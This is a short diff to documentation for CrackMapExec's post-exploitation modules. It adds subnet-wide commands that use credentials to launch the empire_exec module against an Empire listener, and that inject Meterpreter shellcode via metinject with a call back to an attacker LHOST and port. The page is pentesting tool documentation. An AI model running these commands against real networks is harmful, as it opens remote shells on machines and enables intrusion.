@@ -44,7 +44,10 @@ rpc_host=127.0.0.1
 rpc_port=55552
 password=abc123
 ```
-Then 
+Then just run the ```empire_exec``` module and specify the listener name:
+```
+#~ crackmapexec 192.168.10.0/24 -u username -p password -M empire_exec -o LISTENER=test
+```
 
 #Meterpreter
 We can use the ```metinject``` module to directly inject meterpreter into memory using [PowerSploit's](https://github.com/PowerShellMafia/PowerSploit) ```Invoke-Shellcode.ps1``` script.
@@ -67,6 +70,6 @@ msf exploit(handler) > [*] Starting the payload handler...
 
 Then just run the ```metinject``` module and specify the LHOST and LPORT values:
 ```
-#~ crackmapexec 192.168.10.0/24 -M metinject -o LHOST=192.168.10.3 LPORT=8443
+#~ crackmapexec 192.168.10.0/24 -u username -p password -M metinject -o LHOST=192.168.10.3 LPORT=8443
 ```
 
